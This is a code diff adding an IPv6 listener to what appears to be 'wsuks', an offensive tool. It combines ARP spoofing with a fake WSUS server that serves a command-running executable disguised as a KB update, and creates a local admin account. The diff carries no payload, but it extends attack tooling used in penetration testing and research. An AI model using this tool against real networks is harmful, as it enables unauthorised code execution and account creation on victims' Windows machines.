@@ -2,6 +2,7 @@ from functools import partial
 from http.server import HTTPServer
 import logging
 import os
+import threading
 from pprint import pformat
 import random
 import re
@@ -19,6 +20,11 @@ from termcolor import colored
 import ssl
 from ipaddress import ip_address
 import socket
+import netifaces as ni
+
+
+class WSUSIPv6Server(HTTPServer):
+    address_family = socket.AF_INET6
 
 
 class Wsuks:
@@ -32,6 +38,14 @@ class Wsuks:
         except ValueError:
             self.logger.error(f"Interface '{args.interface}' not found! Exiting...")
             exit(1)
+
+        # IPv6 listener address (only used with -6 / --ipv6)
+        self.hostIp6 = None
+        if args.ipv6:
+            self.hostIp6 = self._get_interface_ipv6()
+            if not self.hostIp6:
+                self.logger.error(f"No IPv6 address found on interface '{self.interface}'! Exiting...")
+                exit(1)
         self.local_username = "user" + "".join(random.choice(digits) for i in range(5))
         self.local_password = "".join(random.sample(ascii_letters + digits, 12)) + "1!"
 
@@ -93,6 +107,21 @@ class Wsuks:
                 self.logger.warning("WARNING: LocalAccountTokenFilterPolicy will be to 1 to allow remote administrative connections with local accounts. See README for details.")
         self.logger.success(f"Command to execute: \n{highlight(self.executable_name, 'yellow')} {highlight(self.command, 'yellow')}")
 
+    def _get_interface_ipv6(self):
+        """Return the IPv6 address of the interface, preferring global over link-local addresses."""
+        try:
+            addrs = ni.ifaddresses(self.interface).get(ni.AF_INET6, [])
+        except ValueError:
+            return None
+        addresses = [a["addr"].split("%")[0] for a in addrs if a.get("addr")]
+        global_addrs = [a for a in addresses if not a.lower().startswith("fe80")]
+        if global_addrs:
+            return global_addrs[0]
+        if addresses:
+            # Link-local addresses need the interface as scope
+            return f"{addresses[0]}%{self.interface}"
+        return None
+
     def run(self):
         arpspoofer = ArpSpoofer(self.interface)
         router = Router(self.targetIp, self.hostIp, self.wsusIp, self.wsusPort, self.interface)
@@ -135,6 +164,14 @@ class Wsuks:
 
         http_handler = partial(WSUSBaseServer, update_handler)
         http_server = HTTPServer((self.hostIp, self.wsusPort), http_handler)
+        servers = [http_server]
+        if self.args.ipv6:
+            try:
+                http_server6 = WSUSIPv6Server((self.hostIp6, self.wsusPort), http_handler)
+            except OSError as e:
+                self.logger.error(f"Could not bind IPv6 listener on [{self.hostIp6}]:{self.wsusPort}: {e}. Exiting...")
+                exit(1)
+            servers.append(http_server6)
 
         # Add certificates for HTTPS
         if self.args.tlsCert:
@@ -164,7 +201,8 @@ class Wsuks:
                 context = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
                 context.load_cert_chain(certfile=self.args.tlsCert, keyfile=self.args.tlsCertKey)
                 context.check_hostname = False
-                http_server.socket = context.wrap_socket(http_server.socket, server_side=True)
+                for server in servers:
+                    server.socket = context.wrap_socket(server.socket, server_side=True)
             except ssl.SSLError as e:
                 self.logger.error(f"SSL Error: {e}")
                 self.logger.error("Make sure the TLS certificate is in PEM format. Exiting...")
@@ -172,6 +210,9 @@ class Wsuks:
 
         try:
             self.logger.info(f"Starting WSUS Server on {self.hostIp}:{self.wsusPort}...")
+            if self.args.ipv6:
+                self.logger.info(f"Starting WSUS Server on [{self.hostIp6}]:{self.wsusPort}...")
+                threading.Thread(target=http_server6.serve_forever, daemon=True).start()
             self.logger.info(f"Serving executable as KB: {update_handler.kb_number}")
             http_server.serve_forever()
         except KeyboardInterrupt:
